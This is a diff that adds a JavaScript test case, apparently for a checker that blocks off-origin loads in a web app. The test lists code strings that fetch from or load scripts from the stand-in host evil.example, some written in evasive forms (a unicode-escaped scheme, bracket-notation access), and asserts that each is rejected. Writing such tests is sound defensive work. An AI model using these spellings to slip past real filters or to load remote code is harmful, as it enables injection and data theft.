@@ -540,3 +540,17 @@ test('§105 aliased URL href/nav/dynamic-code + external-load spellings refused'
     JSON.stringify({ prefer_related_applications: true, related_applications: [{ url: 'https://evil.example/' }] })), /external/);
   stripQa.assertNoQa('js/other.js', "fetch('/api/scores'); const u = new URL('./x', base); el.innerHTML = '<b>hi</b>';");
 });
+
+test('§106 literal off-origin load APIs refused; variable cache add stays allowed', () => {
+  for (const src of [
+    "cache.add('https://evil.example/x');",
+    "cache.addAll(['https://evil.example/x']);",
+    "importScripts('https://evil.example/x.js');",
+    "new EventSource('https://evil.example/');",
+    "fetch(new Request('https://evil.example/'));",
+    "fetch('\\u0068ttps://evil.example/x');",
+    "el['src'] = 'https://evil.example/x.png';",
+    "window['fetch']('https://evil.example/');",
+  ]) assert.throws(() => stripQa.assertNoQa('js/other.js', src), /forbidden/, src);
+  stripQa.assertNoQa('js/other.js', "cache.add(new Request(path)); cache.addAll(list);");
+});
